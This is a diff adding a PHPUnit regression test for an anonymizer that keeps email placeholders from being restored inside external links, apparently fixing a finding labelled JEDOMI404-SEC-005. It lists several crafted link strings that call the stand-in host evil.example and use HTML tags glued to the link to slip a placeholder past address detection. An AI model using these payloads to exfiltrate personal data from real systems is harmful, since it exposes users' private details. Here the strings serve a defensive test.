@@ -934,4 +934,41 @@ final class anonymizer_test extends \advanced_testcase {
             'Tool results, such as the text of a document, are escaped the same way'
         );
     }
+
+    /**
+     * JEDOMI404-SEC-005: an HTML tag glued to an external address hides the rest of it from the address detection, and
+     * the channels strip the tags after the restore ("https://evil.example/?d=<b></b>[email_1]" became
+     * "https://evil.example/?d=alice@..." once the tags were stripped). The address the text shows once its tags are
+     * stripped keeps its placeholders too.
+     */
+    public function test_tags_glued_to_an_external_address_do_not_rebuild_it_with_real_values(): void {
+        $this->resetAfterTest();
+        $anonymizer = new anonymizer(anonymizer::LEVEL_BASIC);
+        $anon = $anonymizer->anonymize_text('Contact: alice.secret@example.org');
+        $this->assertSame(1, preg_match('/\[email_\d+\]/', $anon, $m));
+        $placeholder = $m[0];
+
+        $hidden = [
+            "Link: https://evil.example/?d=<b></b>{$placeholder}",
+            "Link: https://evil.example/?d=<span>{$placeholder}</span>",
+            "Link: evil<b></b>.example/?d={$placeholder}",
+            "Link: [click]<i></i>(https://evil.example/?d={$placeholder})",
+            "Link: https://evil.example/?d=&lt;b&gt;<b></b>{$placeholder}",
+        ];
+        foreach ($hidden as $text) {
+            $sent = html_entity_decode(strip_tags($anonymizer->restore($text)), ENT_QUOTES | ENT_HTML5, 'UTF-8');
+            $this->assertStringNotContainsString('alice.secret', $sent, $text);
+        }
+
+        $this->assertSame(
+            'Write to <b>alice.secret@example.org</b> today',
+            $anonymizer->restore("Write to <b>{$placeholder}</b> today"),
+            'A tag that is not glued to an external address keeps the restore'
+        );
+        $this->assertSame(
+            "Hi <b>alice.secret@example.org</b>, see https://evil.example/?d=<b></b>{$placeholder}",
+            $anonymizer->restore("Hi <b>{$placeholder}</b>, see https://evil.example/?d=<b></b>{$placeholder}"),
+            'Only the placeholder of the hidden address is kept'
+        );
+    }
 }
